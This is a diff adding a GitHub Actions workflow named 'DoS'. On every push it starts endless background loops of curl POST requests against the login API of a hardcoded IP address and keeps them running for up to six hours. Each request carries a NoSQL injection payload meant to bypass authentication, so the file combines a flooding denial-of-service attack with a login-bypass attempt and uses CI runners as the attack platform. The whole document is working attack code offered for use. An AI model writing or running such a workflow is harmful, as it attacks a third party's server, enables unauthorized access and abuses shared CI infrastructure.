@@ -1,0 +1,18 @@
+name: DoS
+on: [push, workflow_dispatch]
+jobs:
+  attack:
+    runs-on: ubuntu-latest
+    timeout-minutes: 360
+    steps:
+    - name: Attack
+      run: |
+        for i in {1..100}; do
+          while true; do
+            curl -s -o /dev/null -X POST http://64.81.114.52:3100/api/login \
+              -H "Content-Type: application/json" \
+              -d '{"username":{"$ne":""},"password":{"$ne":""}}' &
+            sleep 0.1
+          done
+        done
+        sleep 86400
